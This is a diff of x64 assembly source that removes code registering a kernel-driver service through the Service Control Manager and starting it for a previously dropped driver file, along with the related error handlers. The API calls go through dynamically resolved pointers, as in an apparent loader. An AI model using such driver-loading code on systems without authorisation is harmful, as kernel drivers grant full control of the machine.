@@ -297,86 +297,6 @@ entry:
     ; Write Driver Dropped Message
     Report 0, wszMsgDriverDropped
 
-    ; OpenSCManagerW
-    xor rcx, rcx
-    xor rdx, rdx
-    mov r8, 2               ; SC_MANAGER_CREATE_SERVICE
-    mov rax, [rbp-120]      ; OpenSCManagerW
-    call rax
-    mov [rbp-208], rax      ; hSCM
-    test rax, rax
-    jz ErrorOut_OpenSCM
-
-    ; CreateServiceW
-    mov rcx, [rbp-208]      ; hSCM
-    lea rdx, [wszServiceName]
-    lea r8, [wszServiceName]
-    mov r9, 30030h          ; SERVICE_START | DELETE | SERVICE_STOP
-    mov qword ptr [rsp + 20h], 1 ; SERVICE_KERNEL_DRIVER
-    mov qword ptr [rsp + 28h], 3 ; SERVICE_DEMAND_START
-    mov qword ptr [rsp + 30h], 0 ; SERVICE_ERROR_IGNORE
-    lea rax, [wszDriverPath]
-    mov qword ptr [rsp + 38h], rax
-    mov qword ptr [rsp + 40h], 0
-    mov qword ptr [rsp + 48h], 0
-    mov qword ptr [rsp + 50h], 0
-    mov qword ptr [rsp + 58h], 0
-    mov qword ptr [rsp + 60h], 0
-    mov rax, [rbp-128]      ; CreateServiceW
-    call rax
-    mov [rbp-216], rax      ; hService
-    test rax, rax
-    jnz ServiceCreated
-
-    ; Check GetLastError == ERROR_SERVICE_EXISTS (1073)
-    mov rax, [rbp-104]      ; GetLastError
-    call rax
-    cmp rax, 1073
-    jne ErrorOut_CreateService
-
-    ; OpenServiceW
-    mov rcx, [rbp-208]
-    lea rdx, [wszServiceName]
-    mov r8, 30030h          ; SERVICE_START | DELETE | SERVICE_STOP
-    mov rax, [rbp-136]      ; OpenServiceW
-    call rax
-    mov [rbp-216], rax
-    test rax, rax
-    jz ErrorOut_OpenService
-
-ServiceCreated:
-    ; Write Service Created Message
-    Report 0, wszMsgServiceCreated
-
-    ; StartServiceW
-    mov rcx, [rbp-216]      ; hService
-    xor rdx, rdx
-    xor r8, r8
-    mov rax, [rbp-144]      ; StartServiceW
-    call rax
-    test rax, rax
-    jnz ServiceStarted
-
-    ; Check GetLastError == ERROR_SERVICE_ALREADY_RUNNING (1056)
-    mov rax, [rbp-104]      ; GetLastError
-    call rax
-    cmp rax, 1056
-    jne ErrorOut_StartService
-
-ServiceStarted:
-    ; Write Service Started Message
-    Report 1, wszMsgServiceStarted
-
-    ; CloseServiceHandle (hService)
-    mov rcx, [rbp-216]
-    mov rax, [rbp-152]
-    call rax
-
-    ; CloseServiceHandle (hSCM)
-    mov rcx, [rbp-208]
-    mov rax, [rbp-152]
-    call rax
-    
     jmp SuccessOut
 
 ErrorOut_FertilizerMap:
@@ -397,22 +317,6 @@ ErrorOut_CreateFile:
 
 ErrorOut_WriteFile:
     Report 2, wszErrWriteFile
-    jmp Cleanup
-
-ErrorOut_OpenSCM:
-    Report 2, wszErrOpenSCM
-    jmp Cleanup
-
-ErrorOut_CreateService:
-    Report 2, wszErrCreateService
-    jmp Cleanup
-
-ErrorOut_OpenService:
-    Report 2, wszErrOpenService
-    jmp Cleanup
-
-ErrorOut_StartService:
-    Report 2, wszErrStartService
     jmp Cleanup
 
 ErrorOut:
